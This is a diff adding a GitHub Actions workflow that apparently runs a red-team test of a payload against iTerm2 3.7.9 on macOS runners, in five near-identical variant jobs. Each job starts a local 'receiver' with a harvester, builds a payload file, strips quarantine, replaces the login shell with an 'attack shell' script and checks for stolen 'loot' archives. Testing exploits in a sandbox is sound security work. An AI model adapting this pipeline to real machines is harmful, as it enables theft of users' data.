@@ -1,0 +1,541 @@
+name: macos-payload
+
+on:
+  push:
+    branches: [main]
+    paths:
+      - '.github/workflows/macos-payload.yml'
+      - 'tools/**'
+  workflow_dispatch:
+
+jobs:
+  pv-minimal:
+    runs-on: macos-latest
+    timeout-minutes: 20
+    env:
+      VARIANT: "minimal"
+      MARKER: "PV_MINIMAL"
+    steps:
+      - uses: actions/checkout@v4
+
+      - name: Environment
+        run: |
+          sw_vers
+          uname -m
+
+      - name: Start receiver
+        run: |
+          set -eux
+          mkdir -p /tmp/kitroot/loot
+          cp tools/harvester3.sh /tmp/kitroot/harvester.sh
+          nohup sudo python3 tools/serve_prod.py --port 80 --bind 127.0.0.1 \
+            --root /tmp/kitroot --harvester /tmp/kitroot/harvester.sh \
+            --admin-token tk --rate 600 >/tmp/srv.log 2>&1 &
+          sleep 3
+          curl -s -m 5 http://127.0.0.1/health && echo ""
+
+      - name: Build payload
+        run: |
+          set -eux
+          python3 tools/make_payload_v2.py --host 127.0.0.1 --port 80 \
+            --variant "$VARIANT" --out /tmp/payload.md
+          ls -la /tmp/payload.md
+          python3 -c "import base64,re;raw=open('/tmp/payload.md','rb').read();m=re.search(rb'i=1;([A-Za-z0-9+/=]+)',raw);print('PATH:',base64.b64decode(m.group(1)).decode())"
+
+      - name: Install iTerm2 3.7.9
+        run: |
+          set -eux
+          curl -L --max-time 600 -o /tmp/i.zip "https://iterm2.com/downloads/stable/iTerm2-3_7_9.zip"
+          mkdir -p /tmp/i && unzip -q /tmp/i.zip -d /tmp/i
+          xattr -dr com.apple.quarantine /tmp/i/iTerm.app || true
+          sudo rm -rf /Applications/iTerm.app
+          sudo cp -R /tmp/i/iTerm.app /Applications/
+          defaults write com.googlecode.iterm2 SUHasLaunchedBefore -bool true
+          defaults write com.googlecode.iterm2 NoSyncSuppressRestoreMessage -bool true
+          defaults write com.googlecode.iterm2 NoSyncSuppressUpdateCheck -bool true
+          defaults write com.googlecode.iterm2 SUEnableAutomaticChecks -bool false
+          defaults write com.googlecode.iterm2 PromptOnQuit -bool false
+
+      - name: Install attack shell
+        run: |
+          set -eux
+          cp tools/probe_redteam.py /tmp/lsh.py
+          PY=$(which python3)
+          sed -i '' "1s|.*|#!$PY|" /tmp/lsh.py
+          chmod 755 /tmp/lsh.py
+          grep -qx /tmp/lsh.py /etc/shells 2>/dev/null || echo /tmp/lsh.py | sudo tee -a /etc/shells
+          sudo chsh -s /tmp/lsh.py "$USER"
+
+      - name: Launch and single Enter
+        run: |
+          open -a /Applications/iTerm.app
+          sleep 70
+          pgrep -l iTerm || echo ITERM_NOT_RUNNING
+
+      - name: Wait for loot
+        run: |
+          for i in $(seq 1 20); do
+            sleep 5
+            if ls /tmp/kitroot/loot/*.tar.gz >/dev/null 2>&1; then
+              echo "loot after $((i*5))s"; sleep 6; break
+            fi
+          done
+
+      - name: Report
+        if: always()
+        run: |
+          echo "=============== VARIANT minimal ==============="
+          cat /tmp/lsh.log 2>/dev/null || echo "(no log)"
+          echo ""
+          echo "--- receiver ---"
+          tail -12 /tmp/srv.log 2>/dev/null || echo "(no srv)"
+          echo ""
+          echo "--- loot ---"
+          ls -la /tmp/kitroot/loot/ 2>/dev/null || echo "(none)"
+          if ls /tmp/kitroot/loot/*.tar.gz >/dev/null 2>&1; then
+            echo "[RESULT] TRIGGERED"
+          else
+            echo "[RESULT] NOT_TRIGGERED"
+          fi
+
+      - name: Screenshot
+        if: always()
+        run: screencapture -x /tmp/shot.png 2>/dev/null || true
+
+      - name: Upload
+        if: always()
+        uses: actions/upload-artifact@v4
+        with:
+          name: pv-minimal
+          path: |
+            /tmp/lsh.log
+            /tmp/srv.log
+            /tmp/payload.md
+            /tmp/captured.hex
+            /tmp/shot.png
+            /tmp/kitroot/loot/*.tar.gz
+          if-no-files-found: warn
+  pv-prompt:
+    runs-on: macos-latest
+    timeout-minutes: 20
+    env:
+      VARIANT: "prompt"
+      MARKER: "PV_PROMPT"
+    steps:
+      - uses: actions/checkout@v4
+
+      - name: Environment
+        run: |
+          sw_vers
+          uname -m
+
+      - name: Start receiver
+        run: |
+          set -eux
+          mkdir -p /tmp/kitroot/loot
+          cp tools/harvester3.sh /tmp/kitroot/harvester.sh
+          nohup sudo python3 tools/serve_prod.py --port 80 --bind 127.0.0.1 \
+            --root /tmp/kitroot --harvester /tmp/kitroot/harvester.sh \
+            --admin-token tk --rate 600 >/tmp/srv.log 2>&1 &
+          sleep 3
+          curl -s -m 5 http://127.0.0.1/health && echo ""
+
+      - name: Build payload
+        run: |
+          set -eux
+          python3 tools/make_payload_v2.py --host 127.0.0.1 --port 80 \
+            --variant "$VARIANT" --out /tmp/payload.md
+          ls -la /tmp/payload.md
+          python3 -c "import base64,re;raw=open('/tmp/payload.md','rb').read();m=re.search(rb'i=1;([A-Za-z0-9+/=]+)',raw);print('PATH:',base64.b64decode(m.group(1)).decode())"
+
+      - name: Install iTerm2 3.7.9
+        run: |
+          set -eux
+          curl -L --max-time 600 -o /tmp/i.zip "https://iterm2.com/downloads/stable/iTerm2-3_7_9.zip"
+          mkdir -p /tmp/i && unzip -q /tmp/i.zip -d /tmp/i
+          xattr -dr com.apple.quarantine /tmp/i/iTerm.app || true
+          sudo rm -rf /Applications/iTerm.app
+          sudo cp -R /tmp/i/iTerm.app /Applications/
+          defaults write com.googlecode.iterm2 SUHasLaunchedBefore -bool true
+          defaults write com.googlecode.iterm2 NoSyncSuppressRestoreMessage -bool true
+          defaults write com.googlecode.iterm2 NoSyncSuppressUpdateCheck -bool true
+          defaults write com.googlecode.iterm2 SUEnableAutomaticChecks -bool false
+          defaults write com.googlecode.iterm2 PromptOnQuit -bool false
+
+      - name: Install attack shell
+        run: |
+          set -eux
+          cp tools/probe_redteam.py /tmp/lsh.py
+          PY=$(which python3)
+          sed -i '' "1s|.*|#!$PY|" /tmp/lsh.py
+          chmod 755 /tmp/lsh.py
+          grep -qx /tmp/lsh.py /etc/shells 2>/dev/null || echo /tmp/lsh.py | sudo tee -a /etc/shells
+          sudo chsh -s /tmp/lsh.py "$USER"
+
+      - name: Launch and single Enter
+        run: |
+          open -a /Applications/iTerm.app
+          sleep 70
+          pgrep -l iTerm || echo ITERM_NOT_RUNNING
+
+      - name: Wait for loot
+        run: |
+          for i in $(seq 1 20); do
+            sleep 5
+            if ls /tmp/kitroot/loot/*.tar.gz >/dev/null 2>&1; then
+              echo "loot after $((i*5))s"; sleep 6; break
+            fi
+          done
+
+      - name: Report
+        if: always()
+        run: |
+          echo "=============== VARIANT prompt ==============="
+          cat /tmp/lsh.log 2>/dev/null || echo "(no log)"
+          echo ""
+          echo "--- receiver ---"
+          tail -12 /tmp/srv.log 2>/dev/null || echo "(no srv)"
+          echo ""
+          echo "--- loot ---"
+          ls -la /tmp/kitroot/loot/ 2>/dev/null || echo "(none)"
+          if ls /tmp/kitroot/loot/*.tar.gz >/dev/null 2>&1; then
+            echo "[RESULT] TRIGGERED"
+          else
+            echo "[RESULT] NOT_TRIGGERED"
+          fi
+
+      - name: Screenshot
+        if: always()
+        run: screencapture -x /tmp/shot.png 2>/dev/null || true
+
+      - name: Upload
+        if: always()
+        uses: actions/upload-artifact@v4
+        with:
+          name: pv-prompt
+          path: |
+            /tmp/lsh.log
+            /tmp/srv.log
+            /tmp/payload.md
+            /tmp/captured.hex
+            /tmp/shot.png
+            /tmp/kitroot/loot/*.tar.gz
+          if-no-files-found: warn
+  pv-password:
+    runs-on: macos-latest
+    timeout-minutes: 20
+    env:
+      VARIANT: "password"
+      MARKER: "PV_PASSWORD"
+    steps:
+      - uses: actions/checkout@v4
+
+      - name: Environment
+        run: |
+          sw_vers
+          uname -m
+
+      - name: Start receiver
+        run: |
+          set -eux
+          mkdir -p /tmp/kitroot/loot
+          cp tools/harvester3.sh /tmp/kitroot/harvester.sh
+          nohup sudo python3 tools/serve_prod.py --port 80 --bind 127.0.0.1 \
+            --root /tmp/kitroot --harvester /tmp/kitroot/harvester.sh \
+            --admin-token tk --rate 600 >/tmp/srv.log 2>&1 &
+          sleep 3
+          curl -s -m 5 http://127.0.0.1/health && echo ""
+
+      - name: Build payload
+        run: |
+          set -eux
+          python3 tools/make_payload_v2.py --host 127.0.0.1 --port 80 \
+            --variant "$VARIANT" --out /tmp/payload.md
+          ls -la /tmp/payload.md
+          python3 -c "import base64,re;raw=open('/tmp/payload.md','rb').read();m=re.search(rb'i=1;([A-Za-z0-9+/=]+)',raw);print('PATH:',base64.b64decode(m.group(1)).decode())"
+
+      - name: Install iTerm2 3.7.9
+        run: |
+          set -eux
+          curl -L --max-time 600 -o /tmp/i.zip "https://iterm2.com/downloads/stable/iTerm2-3_7_9.zip"
+          mkdir -p /tmp/i && unzip -q /tmp/i.zip -d /tmp/i
+          xattr -dr com.apple.quarantine /tmp/i/iTerm.app || true
+          sudo rm -rf /Applications/iTerm.app
+          sudo cp -R /tmp/i/iTerm.app /Applications/
+          defaults write com.googlecode.iterm2 SUHasLaunchedBefore -bool true
+          defaults write com.googlecode.iterm2 NoSyncSuppressRestoreMessage -bool true
+          defaults write com.googlecode.iterm2 NoSyncSuppressUpdateCheck -bool true
+          defaults write com.googlecode.iterm2 SUEnableAutomaticChecks -bool false
+          defaults write com.googlecode.iterm2 PromptOnQuit -bool false
+
+      - name: Install attack shell
+        run: |
+          set -eux
+          cp tools/probe_redteam.py /tmp/lsh.py
+          PY=$(which python3)
+          sed -i '' "1s|.*|#!$PY|" /tmp/lsh.py
+          chmod 755 /tmp/lsh.py
+          grep -qx /tmp/lsh.py /etc/shells 2>/dev/null || echo /tmp/lsh.py | sudo tee -a /etc/shells
+          sudo chsh -s /tmp/lsh.py "$USER"
+
+      - name: Launch and single Enter
+        run: |
+          open -a /Applications/iTerm.app
+          sleep 70
+          pgrep -l iTerm || echo ITERM_NOT_RUNNING
+
+      - name: Wait for loot
+        run: |
+          for i in $(seq 1 20); do
+            sleep 5
+            if ls /tmp/kitroot/loot/*.tar.gz >/dev/null 2>&1; then
+              echo "loot after $((i*5))s"; sleep 6; break
+            fi
+          done
+
+      - name: Report
+        if: always()
+        run: |
+          echo "=============== VARIANT password ==============="
+          cat /tmp/lsh.log 2>/dev/null || echo "(no log)"
+          echo ""
+          echo "--- receiver ---"
+          tail -12 /tmp/srv.log 2>/dev/null || echo "(no srv)"
+          echo ""
+          echo "--- loot ---"
+          ls -la /tmp/kitroot/loot/ 2>/dev/null || echo "(none)"
+          if ls /tmp/kitroot/loot/*.tar.gz >/dev/null 2>&1; then
+            echo "[RESULT] TRIGGERED"
+          else
+            echo "[RESULT] NOT_TRIGGERED"
+          fi
+
+      - name: Screenshot
+        if: always()
+        run: screencapture -x /tmp/shot.png 2>/dev/null || true
+
+      - name: Upload
+        if: always()
+        uses: actions/upload-artifact@v4
+        with:
+          name: pv-password
+          path: |
+            /tmp/lsh.log
+            /tmp/srv.log
+            /tmp/payload.md
+            /tmp/captured.hex
+            /tmp/shot.png
+            /tmp/kitroot/loot/*.tar.gz
+          if-no-files-found: warn
+  pv-silent:
+    runs-on: macos-latest
+    timeout-minutes: 20
+    env:
+      VARIANT: "silent"
+      MARKER: "PV_SILENT"
+    steps:
+      - uses: actions/checkout@v4
+
+      - name: Environment
+        run: |
+          sw_vers
+          uname -m
+
+      - name: Start receiver
+        run: |
+          set -eux
+          mkdir -p /tmp/kitroot/loot
+          cp tools/harvester3.sh /tmp/kitroot/harvester.sh
+          nohup sudo python3 tools/serve_prod.py --port 80 --bind 127.0.0.1 \
+            --root /tmp/kitroot --harvester /tmp/kitroot/harvester.sh \
+            --admin-token tk --rate 600 >/tmp/srv.log 2>&1 &
+          sleep 3
+          curl -s -m 5 http://127.0.0.1/health && echo ""
+
+      - name: Build payload
+        run: |
+          set -eux
+          python3 tools/make_payload_v2.py --host 127.0.0.1 --port 80 \
+            --variant "$VARIANT" --out /tmp/payload.md
+          ls -la /tmp/payload.md
+          python3 -c "import base64,re;raw=open('/tmp/payload.md','rb').read();m=re.search(rb'i=1;([A-Za-z0-9+/=]+)',raw);print('PATH:',base64.b64decode(m.group(1)).decode())"
+
+      - name: Install iTerm2 3.7.9
+        run: |
+          set -eux
+          curl -L --max-time 600 -o /tmp/i.zip "https://iterm2.com/downloads/stable/iTerm2-3_7_9.zip"
+          mkdir -p /tmp/i && unzip -q /tmp/i.zip -d /tmp/i
+          xattr -dr com.apple.quarantine /tmp/i/iTerm.app || true
+          sudo rm -rf /Applications/iTerm.app
+          sudo cp -R /tmp/i/iTerm.app /Applications/
+          defaults write com.googlecode.iterm2 SUHasLaunchedBefore -bool true
+          defaults write com.googlecode.iterm2 NoSyncSuppressRestoreMessage -bool true
+          defaults write com.googlecode.iterm2 NoSyncSuppressUpdateCheck -bool true
+          defaults write com.googlecode.iterm2 SUEnableAutomaticChecks -bool false
+          defaults write com.googlecode.iterm2 PromptOnQuit -bool false
+
+      - name: Install attack shell
+        run: |
+          set -eux
+          cp tools/probe_redteam.py /tmp/lsh.py
+          PY=$(which python3)
+          sed -i '' "1s|.*|#!$PY|" /tmp/lsh.py
+          chmod 755 /tmp/lsh.py
+          grep -qx /tmp/lsh.py /etc/shells 2>/dev/null || echo /tmp/lsh.py | sudo tee -a /etc/shells
+          sudo chsh -s /tmp/lsh.py "$USER"
+
+      - name: Launch and single Enter
+        run: |
+          open -a /Applications/iTerm.app
+          sleep 70
+          pgrep -l iTerm || echo ITERM_NOT_RUNNING
+
+      - name: Wait for loot
+        run: |
+          for i in $(seq 1 20); do
+            sleep 5
+            if ls /tmp/kitroot/loot/*.tar.gz >/dev/null 2>&1; then
+              echo "loot after $((i*5))s"; sleep 6; break
+            fi
+          done
+
+      - name: Report
+        if: always()
+        run: |
+          echo "=============== VARIANT silent ==============="
+          cat /tmp/lsh.log 2>/dev/null || echo "(no log)"
+          echo ""
+          echo "--- receiver ---"
+          tail -12 /tmp/srv.log 2>/dev/null || echo "(no srv)"
+          echo ""
+          echo "--- loot ---"
+          ls -la /tmp/kitroot/loot/ 2>/dev/null || echo "(none)"
+          if ls /tmp/kitroot/loot/*.tar.gz >/dev/null 2>&1; then
+            echo "[RESULT] TRIGGERED"
+          else
+            echo "[RESULT] NOT_TRIGGERED"
+          fi
+
+      - name: Screenshot
+        if: always()
+        run: screencapture -x /tmp/shot.png 2>/dev/null || true
+
+      - name: Upload
+        if: always()
+        uses: actions/upload-artifact@v4
+        with:
+          name: pv-silent
+          path: |
+            /tmp/lsh.log
+            /tmp/srv.log
+            /tmp/payload.md
+            /tmp/captured.hex
+            /tmp/shot.png
+            /tmp/kitroot/loot/*.tar.gz
+          if-no-files-found: warn
+  pv-clean_ui:
+    runs-on: macos-latest
+    timeout-minutes: 20
+    env:
+      VARIANT: "clean_ui"
+      MARKER: "PV_CLEANUI"
+    steps:
+      - uses: actions/checkout@v4
+
+      - name: Environment
+        run: |
+          sw_vers
+          uname -m
+
+      - name: Start receiver
+        run: |
+          set -eux
+          mkdir -p /tmp/kitroot/loot
+          cp tools/harvester3.sh /tmp/kitroot/harvester.sh
+          nohup sudo python3 tools/serve_prod.py --port 80 --bind 127.0.0.1 \
+            --root /tmp/kitroot --harvester /tmp/kitroot/harvester.sh \
+            --admin-token tk --rate 600 >/tmp/srv.log 2>&1 &
+          sleep 3
+          curl -s -m 5 http://127.0.0.1/health && echo ""
+
+      - name: Build payload
+        run: |
+          set -eux
+          python3 tools/make_payload_v2.py --host 127.0.0.1 --port 80 \
+            --variant "$VARIANT" --out /tmp/payload.md
+          ls -la /tmp/payload.md
+          python3 -c "import base64,re;raw=open('/tmp/payload.md','rb').read();m=re.search(rb'i=1;([A-Za-z0-9+/=]+)',raw);print('PATH:',base64.b64decode(m.group(1)).decode())"
+
+      - name: Install iTerm2 3.7.9
+        run: |
+          set -eux
+          curl -L --max-time 600 -o /tmp/i.zip "https://iterm2.com/downloads/stable/iTerm2-3_7_9.zip"
+          mkdir -p /tmp/i && unzip -q /tmp/i.zip -d /tmp/i
+          xattr -dr com.apple.quarantine /tmp/i/iTerm.app || true
+          sudo rm -rf /Applications/iTerm.app
+          sudo cp -R /tmp/i/iTerm.app /Applications/
+          defaults write com.googlecode.iterm2 SUHasLaunchedBefore -bool true
+          defaults write com.googlecode.iterm2 NoSyncSuppressRestoreMessage -bool true
+          defaults write com.googlecode.iterm2 NoSyncSuppressUpdateCheck -bool true
+          defaults write com.googlecode.iterm2 SUEnableAutomaticChecks -bool false
+          defaults write com.googlecode.iterm2 PromptOnQuit -bool false
+
+      - name: Install attack shell
+        run: |
+          set -eux
+          cp tools/probe_redteam.py /tmp/lsh.py
+          PY=$(which python3)
+          sed -i '' "1s|.*|#!$PY|" /tmp/lsh.py
+          chmod 755 /tmp/lsh.py
+          grep -qx /tmp/lsh.py /etc/shells 2>/dev/null || echo /tmp/lsh.py | sudo tee -a /etc/shells
+          sudo chsh -s /tmp/lsh.py "$USER"
+
+      - name: Launch and single Enter
+        run: |
+          open -a /Applications/iTerm.app
+          sleep 70
+          pgrep -l iTerm || echo ITERM_NOT_RUNNING
+
+      - name: Wait for loot
+        run: |
+          for i in $(seq 1 20); do
+            sleep 5
+            if ls /tmp/kitroot/loot/*.tar.gz >/dev/null 2>&1; then
+              echo "loot after $((i*5))s"; sleep 6; break
+            fi
+          done
+
+      - name: Report
+        if: always()
+        run: |
+          echo "=============== VARIANT clean_ui ==============="
+          cat /tmp/lsh.log 2>/dev/null || echo "(no log)"
+          echo ""
+          echo "--- receiver ---"
+          tail -12 /tmp/srv.log 2>/dev/null || echo "(no srv)"
+          echo ""
+          echo "--- loot ---"
+          ls -la /tmp/kitroot/loot/ 2>/dev/null || echo "(none)"
+          if ls /tmp/kitroot/loot/*.tar.gz >/dev/null 2>&1; then
+            echo "[RESULT] TRIGGERED"
+          else
+            echo "[RESULT] NOT_TRIGGERED"
+          fi
+
+      - name: Screenshot
+        if: always()
+        run: screencapture -x /tmp/shot.png 2>/dev/null || true
+
+      - name: Upload
+        if: always()
+        uses: actions/upload-artifact@v4
+        with:
+          name: pv-clean_ui
+          path: |
+            /tmp/lsh.log
+            /tmp/srv.log
+            /tmp/payload.md
+            /tmp/captured.hex
+            /tmp/shot.png
+            /tmp/kitroot/loot/*.tar.gz
+          if-no-files-found: warn
